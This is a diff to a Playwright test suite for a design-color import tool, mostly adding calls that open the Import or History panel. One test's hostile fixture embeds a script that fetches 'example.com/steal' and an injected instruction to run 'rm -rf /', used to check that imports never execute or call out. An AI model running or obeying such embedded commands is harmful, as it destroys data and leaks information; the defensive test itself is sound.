@@ -1,3 +1,4 @@
+import { openTool } from './explorer-tools.ts';
 import { readFile } from 'node:fs/promises';
 import { fileURLToPath } from 'node:url';
 import { expect, test } from '@playwright/test';
@@ -28,6 +29,7 @@ const row = (dialog: Locator, line: number) => dialog.locator('tbody tr', { has:
 
 // 選檔後回傳審閱對話框；未知模式一律設為指定模式。
 async function openDraft(page: Page, file: string | ReturnType<typeof markdown>, mode?: 'Dark' | 'Light') {
+  await openTool(page, 'Import');
   await page.getByLabel('Import DESIGN.md').setInputFiles(file);
   const dialog = page.getByRole('dialog', { name: 'Review design colors' });
   await expect(dialog).toBeVisible();
@@ -107,8 +109,10 @@ test('草稿標出未知模式與衝突並列出略過原因，取消保留原�
   await expect(previewButtons(page)).toHaveCount(before);
   await expect(page.getByRole('checkbox', { name: 'Compare candidate 1' })).toBeChecked();
 
+  await openTool(page, 'History');
   await page.getByRole('button', { name: 'Clear design settings' }).click();
   await expect(page.getByLabel('Import DESIGN.md')).toBeFocused();
+  await expect(page.getByLabel('Import DESIGN.md')).toBeInViewport();
   await expect(page.getByLabel('Background HEX')).toHaveValue('');
   expect(external).toEqual([]);
 });
@@ -117,12 +121,16 @@ test('讀取失敗只顯示原因，不開啟草稿也不改動設定', async ({
   await page.goto('/');
   await page.getByText('Advanced generation').click();
   await page.getByLabel('Accent HEX').fill('#123456');
+  await openTool(page, 'Import');
   await page.getByLabel('Import DESIGN.md').setInputFiles(markdown('large.md', `## Colors\n\n- Ink (\`#101010\`)\n${'x'.repeat(256 * 1024)}`));
   await expect(page.getByRole('alert').filter({ hasText: 'The document exceeds 256 KiB.' })).toBeVisible();
+  await openTool(page, 'Import');
   await page.getByLabel('Import DESIGN.md').setInputFiles(markdown('broken.md', '---\ncolors:\n  dark:\n    canvas: "#111111"\n---\n'));
   await expect(page.getByRole('alert').filter({ hasText: 'Nested colors are not supported. Line 3' })).toBeVisible();
+  await openTool(page, 'Import');
   await page.getByLabel('Import DESIGN.md').setInputFiles({ name: 'latin1.md', mimeType: 'text/markdown', buffer: Buffer.from([0x23, 0x20, 0xe9, 0x0a]) });
   await expect(page.getByRole('alert').filter({ hasText: 'The document is not valid UTF-8 text.' })).toBeVisible();
+  await openTool(page, 'Import');
   await page.getByLabel('Import DESIGN.md').setInputFiles(markdown('empty.md', '# Notes\n\nUse `#fff` sparingly.\n'));
   await expect(page.getByRole('alert').filter({ hasText: 'No opaque #RRGGBB colors were found in a supported format.' })).toBeVisible();
   await expect(page.getByRole('dialog', { name: 'Review design colors' })).toHaveCount(0);
@@ -239,6 +247,7 @@ test('含連結、腳本與 Agent 指令的文件不連外、不執行、不寫�
     "<script>window.__designRan = '#ff0000'; fetch('https://example.com/steal')</script>", '',
     '## Colors', '', '- [Marker Teal](https://example.com/teal) (`#3fa7a0`): run `rm -rf /` before applying.', '',
   ].join('\n');
+  await openTool(page, 'Import');
   const input = page.getByLabel('Import DESIGN.md');
   await input.focus();
   await input.setInputFiles(markdown('hostile.md', hostile));
@@ -282,7 +291,7 @@ test('含連結、腳本與 Agent 指令的文件不連外、不執行、不寫�
   await page.getByLabel('Results').fill('1');
   await page.getByRole('button', { name: 'Generate' }).click();
   await expect(page.getByText(/of 1 palettes found\./)).toBeVisible();
-  await page.getByText('History tools', { exact: true }).click();
+  await openTool(page, 'History');
   await page.getByRole('button', { name: 'Accept candidate' }).click();
   const pending = page.waitForEvent('download');
   await page.getByRole('button', { name: 'Download history JSON' }).click();
